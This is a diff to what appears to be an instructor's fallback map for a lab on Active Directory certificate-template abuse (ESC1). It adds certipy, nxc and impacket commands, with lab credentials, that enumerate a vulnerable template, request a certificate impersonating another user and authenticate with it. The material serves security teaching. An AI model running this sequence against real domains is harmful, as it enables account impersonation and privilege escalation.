@@ -2,14 +2,19 @@
 id: M10-FALLBACK-OUTPUT-MAP
 title: M10 Fallback Output Map
 type: demonstration-asset
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [cadre]
 export: exclude
-last_reviewed: 2026-08-07
+last_reviewed: 2026-09-22
 tags: [fallback, output-map, active-directory, ad-cs, esc1]
 module: M10
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-09-22
 ---
 
 # M10 Fallback Output Map
@@ -18,14 +23,12 @@ Use this map when live LAB-03 execution is unavailable, fragile, or unsuitable d
 
 ## ESC1 Fallback Sequence
 
-| Placeholder | Sanitized evidence category | Expected student interpretation |
-|---|---|---|
-| `<PLACEHOLDER - CONFIRM M10 CERT REQUESTER CONTEXT>` | Output showing the requester context as `m10.certuser` | The requester is the account performing the certificate workflow and is not the requested identity |
-| `<PLACEHOLDER - ENUMERATE OR DISPLAY CODEC-M10-USERAUTH TEMPLATE>` | Template summary showing authentication capability, requester-supplied identity, enrollment through `CODEC-M10-Cert-Enrollers`, and no approval/signature requirement in the lab workflow | The template meets the three ESC1 risk properties used in M10 |
-| `<PLACEHOLDER - REQUEST CERTIFICATE FOR APPROVED IDENTITY>` | Certificate-request result category showing success, pending, denied, or supported failure | The CA/template decision determines whether new identity material is issued |
-| `<PLACEHOLDER - AUTHENTICATE USING ISSUED CERTIFICATE MATERIAL>` | Authentication-result category showing the represented identity context or controlled failure | The issued material can represent the requested identity if the workflow succeeds |
-| `<PLACEHOLDER - APPROVED G.FRING VALIDATION ACTION>` | Approved validation-result category with identity-context proof | The proof is sufficient only when it shows the approved identity context, not just command completion |
-| `<PLACEHOLDER - OPTIONAL J.PINKMAN COMPARISON DEMONSTRATION>` | Optional comparison-result category | The risk is not tied to one specific account; it is tied to identity selection through the template |
+| Command                                                                                                                                                                                                                                                                                                                                             | Sanitized evidence category                                                                   | Expected student interpretation                                                                     |
+| --------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------------- |
+| `certipy-ad find -u m10.certuser@lospollos.local -p 'P@ssw0rd123!' -target 10.10.10.10 -vulnerable` ; find SID: `nxc ldap 10.10.10.10 -d lospollos.local -u w.white -p "Password1" --get-sid`; find RID `impacket-samrdump lospollos.local/m10.certuser:'P@ssw0rd123!'@10.10.10.10`                                                                 | Output showing the requester context as `m10.certuser`                                        | The requester is the account performing the certificate workflow and is not the requested identity  |
+| `certipy-ad req \<br>  -u m10.certuser@lospollos.local \<br>  -p 'P@ssw0rd123!' \<br>  -dc-ip 10.10.10.10 \<br>  -target 10.10.10.10 \<br>  -ca lospollos-HERMANOS-DC-CA \<br>  -template CODEC-M10-UserAuth \<br>  -upn g.fring@lospollos.local \<br>  -sid S-1-5-21-2146669661-3929778639-2536249391-1103 \<br>  -dynamic-endpoint \<br>  -debug` | Certificate-request result category showing success, pending, denied, or supported failure    | The CA/template decision determines whether new identity material is issued                         |
+| `certipy-ad auth -pfx g.fring.pfx -dc-ip 10.10.10.10 `                                                                                                                                                                                                                                                                                              | Authentication-result category showing the represented identity context or controlled failure | The issued material can represent the requested identity if the workflow succeeds                   |
+
 
 ## Supported Failure Interpretation
 
